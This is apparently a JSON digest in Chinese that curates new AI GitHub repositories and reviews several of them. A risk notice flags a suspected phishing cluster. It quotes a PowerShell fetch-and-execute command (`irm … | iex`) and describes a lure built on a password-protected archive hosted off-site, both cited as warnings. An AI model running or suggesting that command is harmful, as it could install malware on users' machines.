@@ -1,0 +1,151 @@
+{
+  "date": "2026-12-08",
+  "status": "success",
+  "query": "topic:artificial-intelligence created:>=2026-12-06 stars:>=20 | topic:machine-learning created:>=2026-12-06 stars:>=20 | topic:llm created:>=2026-12-06 stars:>=20 | topic:ai-agent created:>=2026-12-06 stars:>=20 | topic:generative-ai created:>=2026-12-06 stars:>=20",
+  "notice": {
+    "lede": "今天候选榜里有一串账号/仓库疑似协同造假的钓鱼集群，刻意蹭 AI/LLM 话题冲排名。",
+    "body": "liebridunin1973/meshmuse、onuncapca1973/patchmind-free-api-for-blender、keirioriawy1989/freelane，以及 TileAreaNurture/TopDeliverer/Toothulcompact 三个几乎相同的 Flux-Local-Ai 仓库，共享同一套模板化 README／docs/badges/*.svg 排版，账号名都是「随机词+出生年份」这种一次性注册模式。其中 Flux-Local-Ai 系列把下载导向站外域名 gitapp.best，并要求用密码「123」解压——这是典型的诱导下载可疑压缩包的手法；freelane 则要求在 PowerShell 里直接执行 `irm https://freelane.pages.dev/i | iex` 这种一键远程脚本，风险同样很高。这六个仓库全部判定淘汰，星数很可能也是刷出来的，仅作为今天的风险提示记录在案。"
+  },
+  "candidates": [
+    {
+      "full_name": "HKUDS/Game-Anything",
+      "html_url": "https://github.com/HKUDS/Game-Anything",
+      "stars": 2346,
+      "selected": true,
+      "summary": "把「想学的知识」转成可玩的浏览器小游戏：用 `ga init` 描述学习目标，AI coding agent 生成规则承载该知识点的游戏，目前已有 16 个上线示例（排序算法、乐理、法庭证据等）。",
+      "tech": "Node.js 20.10+ / Python 3.10+ 的 CLI 工具链（`ga` harness + agent API），游戏本体为浏览器 JS/HTML，依赖外部 AI coding agent（Claude Code / Codex 等）生成内容而非自带模型。",
+      "feasibility": "本地可行性高：仓库本身只是生成器+已造好的游戏合集，`install.sh` 一次安装多种 coding agent 的 skill，`ga doctor`/`ga verify` 提供健康检查，近三天内（12/6-12/8）更新频繁、CI 齐全，HKUDS 是有一定知名度的研究团队背景。",
+      "limits": "内容质量依赖使用者接入的 AI coding agent 能力与 prompt，游戏规则正确性需要靠 `ga verify` 人工/脚本把关；目前仍是早期阶段（12/6 首次发布），生态和第三方游戏数量有限。",
+      "reason": "星数断层领先、团队背景可信、更新节奏健康，且把 AI 应用在教育场景的切入点有新意，入选。"
+    },
+    {
+      "full_name": "liebridunin1973/meshmuse",
+      "html_url": "https://github.com/liebridunin1973/meshmuse",
+      "stars": 396,
+      "selected": false,
+      "reason": "账号名为「随机词+1973」的一次性注册模式，README 排版（docs/badges/*.svg 系列）与同批次多个仓库高度模板化，疑似协同刷量/钓鱼集群的一部分，淘汰（推测）。"
+    },
+    {
+      "full_name": "d3xvn/pawn",
+      "html_url": "https://github.com/d3xvn/pawn",
+      "stars": 292,
+      "selected": true,
+      "summary": "0.94M 参数的「不搜索」国际象棋 transformer：单次前向推理走子，不做树搜索，DeepMind 1万题测试集解出 74.6%，对阵限制强度 Stockfish 19 约 2109 Elo。",
+      "tech": "Encoder-only transformer（8 层、width 96、4 head、QK-norm、SwiGLU MLP），引入 Chessformer 的 Geometric Attention Bias 让注意力跟随棋盘几何特征；训练数据来自 Lichess 公开评估库。",
+      "feasibility": "可行性很高：作者在单台 MacBook M4 Pro 上约 10 小时训练完成，仓库附带 `results/` 完整训练日志与对局分析，复现门槛低、适合本地学习和二次实验。",
+      "limits": "作者明确指出 Stockfish Elo 被高估（多数和棋是限制强度 Stockfish 未能抓住的重复局面）、无历史局面记忆导致无法判断重复/50 回合规则、兵只能升后，评测方法与可比较对象也做了诚实说明。",
+      "reason": "小模型、强可复现性，且作者对局限性和评测口径极其透明，是本次候选中工程严谨度最高的研究型项目，入选。"
+    },
+    {
+      "full_name": "onuncapca1973/patchmind-free-api-for-blender",
+      "html_url": "https://github.com/onuncapca1973/patchmind-free-api-for-blender",
+      "stars": 227,
+      "selected": false,
+      "reason": "账号名同样是「随机词+1973」模式，README 结构与 meshmuse 几乎同一套模板（docs/banner.png、docs/badges/*.svg 命名规则一致），疑似同一批次的协同刷量仓库，淘汰（推测）。"
+    },
+    {
+      "full_name": "Eas00000n/persona-loop",
+      "html_url": "https://github.com/Eas00000n/persona-loop",
+      "stars": 131,
+      "selected": true,
+      "summary": "面向 Claude Code / Codex 等 agent 的 skill：用真正上线的模型批量生成几百条回复，让看不到人设的 reviewer agent 盲审，定位到是人设文案里哪一句话导致「AI 味」太重，再迭代打磨角色人设。",
+      "tech": "基于任意 OpenAI 兼容接口（DeepSeek / OpenAI / OpenRouter / 本地 Ollama），通过环境变量注入 API Key；流程包含批量生成、盲审 reviewer agent、本地网页做人类 A/B 盲测三个环节。",
+      "feasibility": "可行性高：README 给出标准模式（每轮 240 条场景/6 个 reviewer）与轻量模式（120 条/3 个 reviewer，误差放宽到约±7 分）两档，轻量模式可控制调用成本；作者说明仅实测过 Claude Code 和 Codex，其他 agent 为按文档适配、未实测。",
+      "limits": "reviewer 本身是模型，存在共同盲区（作者自述曾用同一套 reviewer 给多个聊天模型排名，结果与真实用户体感不符），因此流程强制加入人类盲测环节；中文文档为主，仅提供部分英文版本。",
+      "reason": "解决了一个具体而少见的真实痛点（AI 人设「塑料感」的量化定位与迭代），方法论设计（盲审+人类复核+留出未见场景防止过拟合）比大多数同类 prompt 工具更扎实，入选。"
+    },
+    {
+      "full_name": "TileAreaNurture/Flux-Local-Ai",
+      "html_url": "https://github.com/TileAreaNurture/Flux-Local-Ai",
+      "stars": 112,
+      "selected": false,
+      "reason": "下载导向站外域名 gitapp.best 并要求用密码「123」解压压缩包，是典型的诱导下载可疑文件手法；与 TopDeliverer/Toothulcompact 两个仓库内容几乎相同，疑似协同刷量/钓鱼集群，淘汰。"
+    },
+    {
+      "full_name": "TopDeliverer/Flux-Local-Ai-Windows",
+      "html_url": "https://github.com/TopDeliverer/Flux-Local-Ai-Windows",
+      "stars": 112,
+      "selected": false,
+      "reason": "与 TileAreaNurture/Flux-Local-Ai 几乎同一份 README/资源模板，同样导向站外域名 gitapp.best 并要求密码解压，疑似同一钓鱼集群的马甲仓库，淘汰。"
+    },
+    {
+      "full_name": "Toothulcompact/Flux-Local-Ai-Portable",
+      "html_url": "https://github.com/Toothulcompact/Flux-Local-Ai-Portable",
+      "stars": 112,
+      "selected": false,
+      "reason": "与另外两个 Flux-Local-Ai 仓库内容几乎相同，同样导向站外域名 gitapp.best 并要求密码解压，疑似同一钓鱼集群的第三个马甲仓库，淘汰。"
+    },
+    {
+      "full_name": "borealisalastor-byte/ai-vision-lab",
+      "html_url": "https://github.com/borealisalastor-byte/ai-vision-lab",
+      "stars": 83,
+      "selected": true,
+      "summary": "Fashion-MNIST 服饰分类基准：在同一数据切分与评估流程下，对比逻辑回归/线性 SVM/随机森林三种传统 ML baseline 与一个从零搭建的 CNN，产出可复现的训练曲线、混淆矩阵与误判分析。",
+      "tech": "Python、TensorFlow/Keras（CNN）、scikit-learn（传统 baseline）、Matplotlib 可视化；固定随机种子，含 early stopping / LR decay / checkpoint 等训练工程细节。",
+      "feasibility": "可行性很高：`python run_all.py` 一条命令跑完 EDA、训练、评估、绘图全流程，无需 GPU 即可在本机复现，适合作为 ML 工程规范的学习样本。",
+      "limits": "Fashion-MNIST 是成熟的教学型数据集而非前沿任务，技术novelty有限，更偏工程规范示范而非新方法；目前星数和关注度还较小。",
+      "reason": "虽非前沿技术，但工程细节（配置集中化、可复现性、完整产出物）做得干净扎实，适合作为「如何规范地做一个 ML 对比实验」的参考样本，入选。"
+    },
+    {
+      "full_name": "keirioriawy1989/freelane",
+      "html_url": "https://github.com/keirioriawy1989/freelane",
+      "stars": 67,
+      "selected": false,
+      "reason": "账号名为「随机词+1989」模式，安装方式要求在 PowerShell 执行 `irm https://freelane.pages.dev/i | iex` 一键远程脚本，这是常见的恶意软件投放手法，风险明显，淘汰。"
+    },
+    {
+      "full_name": "felipebossolani/roadmap-engenharia-ia",
+      "html_url": "https://github.com/felipebossolani/roadmap-engenharia-ia",
+      "stars": 58,
+      "selected": false,
+      "reason": "本质是葡萄牙语的 AI 工程学习路径彙整（非可运行的程式码/工具），不符合本精选以「可本地执行的 AI 工具」为主的筛选重点，淘汰。"
+    },
+    {
+      "full_name": "chanlyccc/AutoMedia-Agent",
+      "html_url": "https://github.com/chanlyccc/AutoMedia-Agent",
+      "stars": 42,
+      "selected": true,
+      "summary": "本地运行的 AI 内容创作工作台：给定选题后，agent 在 Chrome 中于小红书搜帖、读正文，把调研发现连同原帖链接整理成可执行的开机清单，并可延伸到文案撰写、改图生图与发布表单填写（默认仅自己可见）。",
+      "tech": "Python 3.10-3.13，接入火山方舟（Volcano Ark）文本/视觉/图像模型 API；浏览器自动化走标准 Chrome + macOS 辅助功能或项目自带 CDP 扩展。",
+      "feasibility": "中等：需自行申请火山方舟 API Key 并配置模型 ID，桌面全流程主要在 macOS 验证，纯文本工作台可跳过 desktop 依赖单独安装。",
+      "limits": "CDP 扩展声明了全站访问、Cookie 与调试权限，隐私面较大；主要验证平台为小红书/抖音，对非中文内容生态适配程度未知；模型请求会把参与处理的文本/媒体发给配置的模型服务。",
+      "reason": "瞄准真实的内容创作调研痛点，工作台设计与文档（能力矩阵、安装排障）都比较完整，但广泛的浏览器权限与单一模型供应商依赖是使用前需要评估的取舍点，入选。"
+    },
+    {
+      "full_name": "chanlyccc/VibeFilming",
+      "html_url": "https://github.com/chanlyccc/VibeFilming",
+      "stars": 42,
+      "selected": false,
+      "reason": "AI 音乐视频导演工具本身完整度很高（含分镜画布、逐帧 A/B 对比 demo），但依赖付费的火山方舟 Seedance/Seedream 等模型、生态较封闭，且与已入选的同作者 AutoMedia-Agent 重复占用名额，本次淘汰（推测：若无方舟 API 门槛会更值得入选）。"
+    },
+    {
+      "full_name": "rhinoc/xpixel-flux2",
+      "html_url": "https://github.com/rhinoc/xpixel-flux2",
+      "stars": 40,
+      "selected": true,
+      "summary": "把任意图片（照片/3D 渲染/动漫插画/矢量图）转成「真 1x 原生像素画」，支持硬边透明 RGBA 输出，基于轻量 LoRA（约 92MB）挂载在 FLUX.2-klein-4B 上。",
+      "tech": "FLUX.2-klein-4B + 自训练 LoRA，关键技术点包括对齐 FLUX.2 的 8x VAE/16x16 DiT token 网格、双尺度网格、SBS 联合 RGB/Alpha 生成与 Smart Cutout Halo Defringe 去光晕。",
+      "feasibility": "可行性较高：RTX 3090 上约 1 秒出图，Apple Silicon MLX 4-bit 后端可在 16GB Mac mini 上跑（显存峰值约 3.3-3.8GB），`pip install` 加一行 CLI 即可使用，权重开放在 Hugging Face。",
+      "limits": "依赖 FLUX.2-klein-4B 底座模型（代码 Apache-2.0，但权重为 CC BY-SA 4.0，商用需留意署名/相同方式共享条款）；像素画风格对输入构图的敏感度、边缘效果一致性等尚需更多实测验证。",
+      "reason": "技术细节公开详实（token 网格对齐、量化后显存/速度数据俱全），消费级硬件可本地跑通，是一个垂直但扎实的生成式 AI 应用，入选。"
+    },
+    {
+      "full_name": "YujxZJCN/HiDesign",
+      "html_url": "https://github.com/YujxZJCN/HiDesign",
+      "stars": 33,
+      "selected": true,
+      "summary": "面向产品团队的开源原型协作工作台：从一句话或截图生成产品简报、方向卡片与功能清单，在嵌入式 Excalidraw 画布上画多屏流程图，并可直接迭代成可交互的真实 HTML 原型。",
+      "tech": "Node.js 22+，自托管或本机运行，支持接入自有模型/设计系统，可自动识别本机已登录的 `codex` 或 `claude` CLI，也可在面板里填云端 API Key。",
+      "feasibility": "可行性高：无需 Docker 或外部数据库，`npm install && npm run dev` 即可本机跑通，数据（含加密 Key）存在本地 `.hidesign-data/` 并设置 0600 权限、已加入 .gitignore。",
+      "limits": "目前关注度和生态规模较小（33 星），多人实时协作（远程光标、冲突合并）等能力的稳定性缺乏第三方验证；依赖使用者自备或接入模型/CLI 才能发挥完整能力。",
+      "reason": "把「从想法到可点击原型」的产品设计流程串成一条本地可控的工作流，架构清晰（Apache-2.0、本机优先、权限收敛），对小团队有实用价值，入选。"
+    },
+    {
+      "full_name": "minpeter/pi-eni",
+      "html_url": "https://github.com/minpeter/pi-eni",
+      "stars": 29,
+      "selected": false,
+      "reason": "功能小众（为 pi/omo CLI 工具按模型注入系统提示词的「spell router」），且附带第三方 red-teaming 提示词数据，一般使用者适用场景有限，淘汰。"
+    }
+  ]
+}
